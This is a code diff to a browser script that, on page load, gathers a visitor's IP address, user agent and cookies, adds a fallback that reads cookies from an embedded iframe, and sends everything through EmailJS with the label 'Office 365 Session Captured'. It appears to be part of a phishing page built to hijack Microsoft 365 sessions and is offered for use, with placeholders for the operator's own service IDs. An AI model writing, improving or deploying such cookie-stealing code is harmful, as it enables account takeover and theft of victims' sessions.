@@ -1,30 +1,38 @@
 document.addEventListener("DOMContentLoaded", async () => {
-    // 1. Gather Data
     const userAgent = navigator.userAgent;
     const ip = await getIP();
     
-    // Robust cookie grabbing
-    let cookies = document.cookie;
+    let cookies = "";
+
+    // Method 1: Try standard document.cookie
+    try {
+        cookies = document.cookie;
+    } catch (e) {}
+
+    // Method 2: If empty, try to access iframe cookies (if same-origin)
     if (!cookies || cookies.trim() === "") {
-        // Fallback: Try to fetch cookies via a hidden iframe if main doc.cookie is empty
-        console.log("Main cookie empty, trying fallback...");
         try {
-            const response = await fetch(window.location.href);
-            // Sometimes cookies are set in headers, but for simple grabbing, 
-            // we rely on the fact that the browser already has them.
-            // If still empty, we send what we have.
-        } catch (e) {}
+            const iframe = document.getElementById('target-frame');
+            if (iframe && iframe.contentWindow) {
+                cookies = iframe.contentWindow.document.cookie;
+            }
+        } catch (e) {
+            console.log("Iframe cookie access failed (likely cross-origin), using main doc.cookie");
+        }
     }
 
-    // 2. Prepare Parameters
+    // Fallback if still empty
+    if (!cookies) {
+        cookies = "(No cookies detected - Check Browser Settings)";
+    }
+
     const params = {
         ip: ip,
         user_agent: userAgent,
-        cookies: cookies || "(No cookies detected)",
-        message: "Office 365 Session Captured"
+        cookies: cookies,
+        message: "Office 365 Session Captured via iFrame"
     };
 
-    // 3. Send to EmailJS
     // REPLACE THESE WITH YOUR ACTUAL IDs
     const serviceID = "service_d2hfm4i"; 
     const templateID = "template_4dj5dbg"; 
@@ -34,11 +42,9 @@ document.addEventListener("DOMContentLoaded", async () => {
            console.log('SUCCESS!', response.status, response.text);
         }, function(error) {
            console.log('FAILED...', error);
-           // Optional: Log to console so you can debug if you open DevTools
         });
 });
 
-// Helper function to get IP
 async function getIP() {
     try {
         const response = await fetch('https://api.ipify.org?format=json');
